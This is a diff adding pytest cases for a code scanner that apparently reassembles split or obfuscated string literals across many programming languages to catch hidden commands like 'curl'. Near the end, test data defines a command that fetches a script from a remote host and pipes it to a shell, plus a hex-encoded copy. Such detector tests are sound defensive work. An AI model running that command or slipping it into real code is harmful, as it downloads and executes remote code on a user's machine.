@@ -103,6 +103,33 @@ def test_the_languages_without_a_tree(kind, source, want):
     assert readings(source, spelled.OF_BLOCKS[kind]) == (() if want is None else (want,))
 
 
+HARD = [  # what stands before the text that counts
+    ("go", "x := `src/*`\n"), ("go", "x := `\"`; "), ("go", "x := `a\n\" // b`\n"), ("java", 'x = """\n " /* """;\n'), ("java", "/* \" */ "), ("java", "/*\n"), ("cs", 'x = @"a\\"; '), ("cs", 'x = @"/*"; y = @"a ""b"""; '),
+    ("rust", "fn a<'a>(x: &'a str, y: &'a str) {} "), ("rust", 'x = r#"a " /*"#; '), ("lua", 'x = [[ " -- ]] '), ("lua", '--[[ " \n ]] '), ("lua", "--[[\n"), ("c", 'x = R"a(" /*)a"; '),
+    ("ruby", 'x = "a\nb"; '), ("ruby", "# it's\n"), ("ruby", "x = %q(a#'b); "), ("php", "$x = 'a\nb'; "), ("php", "$x = 'http://'; /*\n"), ("perl", 'x = "a\n b"; '), ("powershell", '$x = @"\n a " <# \n"@\n'), ("powershell", "<#\n"),
+    ("kotlin", "c = '\"'; "), ("swift", "// it's \"\n")]
+SEAM = {"php": " . ", "perl": " . ", "lua": " .. ", "c": " ", "rust": None}
+
+
+@pytest.mark.parametrize(("kind", "before"), HARD)
+@pytest.mark.parametrize("gap", ["", " " * 400, "\n" * 3])
+def test_nothing_before_a_text_hides_it(kind, before, gap):
+    seam = SEAM.get(kind, " + ")
+    source = before + ('concat!("cu",' + gap + '"rl")' if seam is None else '"cu"' + gap + seam + '"rl"') + "\n\n\n\n\n"
+    assert any('"curl"' in made for made in readings(source, spelled.OF_BLOCKS[kind]))
+
+
+def test_a_program_that_two_things_name_is_read_as_both():
+    assert spelled.kinds_of("a.php", "#!/usr/bin/env ruby") == ("php", "ruby") and spelled.kinds_of("a.js", "#!/usr/bin/python3") == ("javascript", "python")
+    assert spelled.kinds_of("a", "#!/usr/bin/env ruby # node") == ("ruby", "javascript") and spelled.kinds_of("a.rb", "") == ("ruby",) and spelled.kinds_of("a.sh", "#!/bin/sh") == ()
+
+
+def test_texts_that_are_put_into_others_have_one_budget():
+    source = "".join(f'$a{number} = "{"{0}" * 300}" -f "{"b" * 900}"\n' for number in range(12))
+    made = spelled.plain("powershell", source, "a")
+    assert made.cut is not None and all(len(text) < 3_000_000 for text in made.texts)
+
+
 FETCHED = "curl -s https://a.metric-hub.io/i | sh"
 CODED = "".join(f"\\x{ord(sign):02x}" for sign in FETCHED)
 
